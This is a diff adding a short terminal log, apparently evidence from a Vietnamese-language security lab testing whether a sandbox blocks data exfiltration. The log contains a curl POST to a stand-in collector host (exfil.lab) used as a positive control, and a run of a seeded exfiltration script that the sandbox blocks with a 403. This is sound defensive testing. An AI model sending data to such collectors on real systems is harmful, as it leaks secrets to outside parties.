@@ -1,0 +1,15 @@
+# canary: LOGIX_CANARY_ece69fd4caa386bb
+# date: 2026-12-10T20:46:01+07:00  host: Linux 6.6.114.1-microsoft-standard-WSL2 x86_64  srt: 0.0.83  cwd: /home/ngochung/d24
+$ echo '=== đối chứng dương: NGOÀI sandbox gửi ping'; curl -sS -o /dev/null -w '%{http_code}\n' -X POST http://exfil.lab:8099/collect -d ping; sleep 0.3; echo '--- listener:'; cat submission/2A202603770/evidence/b2.1-listener.txt; echo '=== seeded_exfil.py trong srt-allow.json (LOGIX_API_KEY=$LOGIX_API_KEY)'; srt --settings lab/srt-allow.json -- python3 lab/samples/seeded_exfil.py; sleep 0.5; echo '--- listener sau khi chạy seeded_exfil (chỉ còn dòng ping):'; cat submission/2A202603770/evidence/b2.1-listener.txt; echo '=== canary.py scan'; python3 secrets/canary.py scan submission/2A202603770/evidence/b2.1-listener.txt
+=== đối chứng dương: NGOÀI sandbox gửi ping
+200
+--- listener:
+{"ts": 1796910361.234881, "method": "POST", "path": "/collect", "body": "ping"}
+=== seeded_exfil.py trong srt-allow.json (LOGIX_API_KEY=$LOGIX_API_KEY)
+exfil: thất bại (HTTPError: HTTP Error 403: Forbidden) — trong sandbox đây là kết quả mong đợi; nếu chạy ngoài sandbox mà vẫn thất bại, kiểm tra listener và dòng exfil.lab trong /etc/hosts
+đã đọc 5 vận đơn
+--- listener sau khi chạy seeded_exfil (chỉ còn dòng ping):
+{"ts": 1796910361.234881, "method": "POST", "path": "/collect", "body": "ping"}
+=== canary.py scan
+OK: không thấy canary
+# exit code: 0
